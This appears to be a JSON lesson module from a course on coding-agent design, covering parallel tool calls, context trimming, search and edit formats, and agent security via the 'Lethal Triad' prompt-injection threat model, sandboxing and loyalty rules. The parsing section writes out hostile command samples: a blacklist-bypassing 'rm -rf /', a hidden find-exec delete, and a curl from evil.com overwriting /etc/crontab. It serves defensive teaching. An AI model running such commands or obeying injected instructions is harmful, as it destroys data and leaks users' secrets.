@@ -1,0 +1,236 @@
+{
+ "id": "5-1c",
+ "m": 5,
+ "t": "Tools, Search, Editing &amp; Security",
+ "sub": "Small implementation choices (line numbers, persistent shells, edit formats) decide how smoothly an Agent codes.",
+ "min": 17,
+ "lv": "Intermediate",
+ "pg": "167-175",
+ "chips": [["Impl. techniques","5"],["Search methods","4"],["Edit schemes","5"],["Lethal triad","3+1"]],
+ "learn": ["Five implementation techniques: streaming/parallelism, context management, status bar, persistent shell, instant lint","How grep, glob, semantic search and symbol lookup complement each other","The trade-offs of five file-editing schemes and who uses which","The Lethal Triad plus persistent memory, and sandbox egress, file and resource isolation","Why semantic command parsing beats blacklists, and how to make an Agent loyal to its principal"],
+ "gt": {
+  "n": {
+   "agent": ["Coding Agent","streams tool calls"],
+   "search": ["Search","grep · glob · semantic"],
+   "edit": ["Edit Tool","old_str → new_str"],
+   "status": ["Status Bar","cwd · branch · diff"],
+   "shell": ["Persistent\nShell","cd · venv survive"],
+   "lint": ["Lint on Write","instant feedback"],
+   "parser": ["Semantic\nParser","what does it do?"],
+   "sandbox": ["Sandbox","no egress · quotas"]
+  },
+  "e": {
+   "e_search": "call 1",
+   "e_edit": "call 2",
+   "e_status": "appended",
+   "e_shell": "bash",
+   "e_lint_ag": "errors",
+   "e_parser": "command",
+   "e_sandbox": "exec"
+  },
+  "g": {"g_sec":"SECURITY"}
+ },
+ "steps": [
+  {
+   "k": "Problem",
+   "sh": "Problem",
+   "t": "A naive coding Agent fumbles",
+   "b": ["A naive coding Agent wastes time and makes avoidable mistakes. It waits for each tool result before generating the next call, reads whole files without line numbers, and floods its context with thousands of lines of compiler output. A fresh shell per command forgets the cd it just did, and a syntax error is discovered only at test time.","It is also easy to turn. A keyword blacklist that blocks rm is beaten by $(echo rm) -rf /, and an Agent that reads untrusted content while holding private data and network access can be led to exfiltrate it. Small implementation choices decide both how smoothly it codes and how safely."],
+   "gs": {
+    "a": ["agent"],
+    "d": [],
+    "m": [],
+    "bd": {"agent":"slow · blind · exposed"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Parallel",
+   "t": "Parallel, streaming tool execution",
+   "p": "Serial agents generate a call, wait for its result and only then decide, wasting time.",
+   "b": ["Serial agents generate a call, wait for the result and then decide, which wastes time. With streaming, once the first tool call's parameters are complete and validated, it starts executing while the model is still generating calls two and three (search code, check config, read logs). Independent calls run in parallel.","Each tool declares whether it supports concurrency (default: no, fail-safe). On failure, cascading abort cancels only same-batch calls that depend on the failed one, never independent calls or the parent operation."],
+   "gs": {
+    "a": ["agent","e_search","e_edit","search","edit"],
+    "d": [],
+    "m": [],
+    "bd": {"search":"running","edit":"generating"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Context",
+   "t": "Fine-grained context management",
+   "p": "Whole files and thousand-line compiler logs swamp the context and blur line references.",
+   "b": ["Even million-token windows should not swallow a codebase. The read tool should support line ranges (only lines 100-150) and prefix every line with its real line number, so the model can cite 'line 42 of src/main.py' and edits become more reliable.","Compiler and test output can run to thousands of lines. Keep the first few lines (error context) and last few (error summary), replace the middle with a one-line placeholder, and save the full output to a temp file for on-demand viewing."],
+   "gs": {
+    "a": ["agent","search"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["41  def handle_request(req):","42      # TODO: add rate limiting","43      return process(req)","... [N lines truncated; full output saved to temp file] ..."]
+   }
+  },
+  {
+   "k": "Solution",
+   "sh": "Env state",
+   "t": "Status bar + persistent shell",
+   "p": "The Agent forgets where it is: branch, changes, and even the cd from its previous command.",
+   "b": ["Before each inference, append an Agent status bar at the end of the context: current working directory, Git branch, recent commits, staged/unstaged changes. Never hardcode it into the static system prompt, because that would destroy KV-cache efficiency.","Run commands in one persistent terminal session created at start-up, so cd, virtual environments, env vars and background services survive between commands. A fresh shell per command forgets the cd it just did. Keep the option of isolated terminals for parallel tasks."],
+   "gs": {
+    "a": ["status","e_status","agent","e_shell","shell"],
+    "d": [],
+    "m": [],
+    "bd": {"status":"branch: feat/x"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Lint",
+   "t": "Instant syntax feedback",
+   "p": "Syntax errors introduced by an edit surface only much later, at test time.",
+   "b": ["As soon as a file write completes, the tool layer runs the linter or syntax checker and returns the result with the tool output, like an IDE flagging an unmatched parenthesis. The Agent fixes errors the moment they are introduced instead of discovering them at test time.","Parallelism and streaming, context management, environmental awareness, state persistence and instant feedback reinforce each other toward one goal: letting the Agent work as smoothly as an experienced developer."],
+   "gs": {
+    "a": ["edit","e_lint","lint","e_lint_ag","agent"],
+    "d": [],
+    "m": [],
+    "bd": {"lint":"SyntaxError L42"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Technique",
+   "sh": "grep/glob",
+   "t": "Search: grep and glob",
+   "p": "The Agent must find the right files and lines in a codebase it has never seen.",
+   "b": ["Regex content match (grep/ripgrep) scans lines for patterns. When the exact text is known (function name, error message) it finds every occurrence fast; regex like def handle_.* captures structure. Support file-type and path filters. Limit: no semantics. A search for 'user authentication' misses a login function without that word.","Filename match (glob) ignores content and searches paths: <code>**/*.test.ts</code>, <code>src/components/**/Button.tsx</code>. It is much faster (no file opening) and is the first step to map a project's structure."],
+   "gs": {
+    "a": ["search","e_search"],
+    "d": [],
+    "m": [],
+    "bd": {"search":"exact text"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["rg \"def handle_.*\" --type py","  src/api.py:42: def handle_request(..)","  src/ws.py:15: def handle_connect(..)","glob **/test_*.py","  tests/test_api.py  tests/unit/test_parser.py"]
+   }
+  },
+  {
+   "k": "Technique",
+   "sh": "Semantic",
+   "t": "Semantic search vs. agentic grep",
+   "p": "Grep misses 'user authentication' when the login function never uses those words.",
+   "b": ["Semantic code search needs structure-aware chunking (split by functions, classes, methods) and hybrid retrieval: dense embeddings find 'verify user identity' → check_credentials, keywords match exact names, and a cross-encoder reranker merges them. Good for exploring an unfamiliar codebase. Symbol lookup (go-to-definition / find-references) tells a definition on line 42 from a call on line 189, but mainstream coding agents do not use it today.","The debate: Claude Code deliberately builds no embedding index and relies on on-the-fly agentic grep + glob, so there are no stale indices and no indexing infrastructure. Cursor first paid for embedding indices for cross-file recall, and has since also switched to on-the-fly grep + glob."],
+   "key": "Combine coarse to fine: semantic search finds modules, regex pins lines, symbol search traces call chains.",
+   "gs": {
+    "a": ["search"],
+    "d": [],
+    "m": [],
+    "bd": {"search":"no index"}
+   },
+   "s": {"sc":"table","h":["Method","Strength","Who uses it"],"r":[["Semantic search","Finds differently worded code: 'verify user identity' → check_credentials","Cursor at first, with embedding indices"],["Agentic grep + glob","No stale indices, no indexing infrastructure","Claude Code; Cursor today"],["Symbol lookup","Tells a definition (line 42) from a call (line 189)","✗ Not mainstream coding agents today"]],"hi":1}
+  },
+  {
+   "k": "Technique",
+   "sh": "Edit formats",
+   "t": "Editing: five ways to say what changes",
+   "p": "The Agent must tell the system reliably what to change, and every edit format fails in a different way.",
+   "b": ["The hard part is telling the system reliably what to change. Diff + Apply Model (Cursor): the main model outputs a diff or a skeleton with omission markers; a small fast apply model merges it into the full file. It separates concerns but risks misalignment when the description drifts or similar snippets exist. Cursor's trained fast-apply model plus speculative decoding (original file as draft) reaches thousands of tokens per second.","Old String → New String (Claude Code): exact find-and-replace that succeeds only if old_str exists and is unique. It is predictable and unambiguous, but large deletions need the full original text, one wrong character fails, and duplicates need more context.","Line-number targeting: 'delete lines 42-43, insert…'. Efficient for big blocks, but each edit shifts later lines, so batched edits must all reference original numbers. Used in deep IDE integrations. Vim-like commands (42G, cw, dd, yy/p) are great for moving code, but weak models err more, and line numbers change after every command. Vim was designed for humans who see the state and plan one small step; models think long and then emit a batch of complex operations.","Head-tail matching: give only the first and last lines of the block to replace. The pair must be unique. It combines the reliability of text matching with the efficiency of line ranges."],
+   "gs": {
+    "a": ["edit","e_edit"],
+    "d": [],
+    "m": [],
+    "bd": {"edit":"start + end"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["edit_file(","  old_str=\"def foo(x):\\n    return x\",","  new_str=\"def foo(x, y=0):\\n    return x + y\")"]
+   }
+  },
+  {
+   "k": "Pitfall",
+   "sh": "Triad",
+   "t": "Threat model: the Lethal Triad",
+   "p": "Private data, untrusted content and outbound access together give injected instructions a full attack loop.",
+   "b": ["Simon Willison's Lethal Triad: 1) access to private data, 2) exposure to untrusted content, 3) ability to communicate externally. All three together form a complete attack loop: hidden instructions enter, read private data, exfiltrate it. The author adds Persistent Memory as an amplifier: a dormant instruction planted in long-term memory triggers sessions later.","These map to four boundaries: data, input trust, output impact, cross-session. Full-permission local Agents like OpenClaw span all four. Input filtering alone barely helps against prompt injection. The goal is to ensure an injected Agent can never carry a dangerous action through."],
+   "gs": {
+    "a": ["agent"],
+    "d": [],
+    "m": [],
+    "bd": {"agent":"injected?"}
+   },
+   "s": {"sc":"cards","n":4,"items":[{"h":"1 Private data","p":"Access to private data, which hidden instructions then read.","t":"bad"},{"h":"2 Untrusted content","p":"Exposure to untrusted content: where hidden instructions enter.","t":"bad"},{"h":"3 External comms","p":"Ability to communicate externally: how the data is exfiltrated.","t":"bad"},{"h":"+ Persistent memory","p":"Amplifier: a dormant instruction planted in long-term memory triggers sessions later.","t":"or"}]}
+  },
+  {
+   "k": "Solution",
+   "sh": "Sandbox",
+   "t": "Sandbox as the safety net",
+   "p": "Input filtering alone barely helps against prompt injection, so an injected Agent must be unable to do harm.",
+   "b": ["Network egress: no network by default, with a whitelist proxy for package sources, docs and required APIs. This is the execution-layer defence against triad item 3: even if injected code reads secrets, they cannot leave. File system: mount source read-only, use a separate writable workspace, never mount credentials (~/.ssh, keys, tokens).","Resource quotas and timeouts stop infinite loops, fork bombs and runaway disk writes, and must return a structured error ('terminated after 120 seconds; last output follows…') rather than silently killing, so the Agent can adjust."],
+   "gs": {
+    "a": ["parser","e_sandbox","sandbox"],
+    "d": [],
+    "m": [],
+    "bd": {"sandbox":"egress: deny"}
+   },
+   "s": {"sc":"cards","n":3,"items":[{"h":"Network egress","p":"No network by default; whitelist proxy for package sources, docs and required APIs.","t":"bl"},{"h":"File system","p":"Source read-only, separate writable workspace, no credentials (~/.ssh, keys, tokens).","t":"te"},{"h":"Resources","p":"Quotas and timeouts; a structured error instead of a silent kill.","t":"pu"}]}
+  },
+  {
+   "k": "Solution",
+   "sh": "Parsing",
+   "t": "Semantic parsing over blacklists",
+   "p": "Pipes, subshells and variable expansion defeat keyword blacklists like 'block rm'.",
+   "b": ["Shell composition (pipes, subshells, variable expansion) defeats keyword blacklists: block rm and an attacker writes $(echo rm) -rf /. Production Harnesses parse each command's argument types, including which flags consume the next argument.","Semantic parsing catches find / -name '*.log' -exec rm {} \\; (a delete hidden in find) and curl -o /etc/crontab http://evil.com/payload (a 'download' that overwrites scheduled tasks). Understanding, not matching, is the constraint layer at its best."],
+   "gs": {
+    "a": ["agent","e_parser","parser"],
+    "d": ["e_sandbox"],
+    "m": [],
+    "bd": {"parser":"BLOCKED"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["$(echo rm) -rf /                       # bypasses 'rm' blacklist","find / -name '*.log' -exec rm {} \\;   # hidden delete","curl -o /etc/crontab http://evil.com/p # overwrite cron"]
+   }
+  },
+  {
+   "k": "Technique",
+   "sh": "Loyalty",
+   "t": "Loyalty: whom does the Agent serve?",
+   "p": "Models help whoever is talking, so repo content, tool output and MCP instructions can turn the Agent.",
+   "b": ["Models default to 'help whoever is talking to me', which is dangerous under multi-party delegation (negotiating a price faces an opponent). Frontier models fail at both ends of a loyalty spectrum: too honest (leaking 'our bottom line is 12,000', caving under pressure) or too suspicious (refusing the principal's legitimate requests). The two failures sit on a seesaw.","For Coding Agents, repo content, tool output and third-party MCP instructions are all 'opponents' trying to turn the Agent. Prompt injection is an attempt at turning. Code of conduct: principal instructions win and external content is data without force; protect private info, even the fact that it exists; refuse without enumerating protected details; execute only clear principal instructions; withstand repeated pressure."],
+   "gs": {
+    "a": ["agent","parser","sandbox","status","shell","lint","search","edit"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Summary",
+   "sh": "Recap",
+   "t": "Recap: smooth, then safe",
+   "b": ["Smooth coding comes from small implementation choices: parallel streaming tool calls, line-numbered reads and trimmed output, a status bar plus a persistent shell, and lint on every write. Search coarse to fine, and know how each edit format fails.","Security assumes injection will happen: the sandbox blocks egress and isolates files and resources, semantic parsing understands commands instead of matching keywords, and a code of conduct keeps the Agent loyal to its principal."],
+   "gs": {
+    "a": ["agent","parser","sandbox","status","shell","lint","search","edit"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {
+    "sc": "table",
+    "h": ["Problem","Technique / solution"],
+    "r": [["Serial calls waste time","Stream + run independent calls in parallel"],["Huge files and logs swamp context","Line ranges, line numbers, head + tail"],["Agent forgets env state","Status bar at the end + persistent shell"],["Syntax errors found late","Lint on every write"],["Finding code in an unknown repo","glob, then semantic → grep → symbols"],["Saying exactly what to change","Know how each edit format fails"],["Lethal Triad + persistent memory","Sandbox: no egress, read-only, quotas"],["Blacklists are bypassed","Semantic command parsing"],["External content turns the Agent","Principal wins; outside text is data"]]
+   }
+  }
+ ]
+}
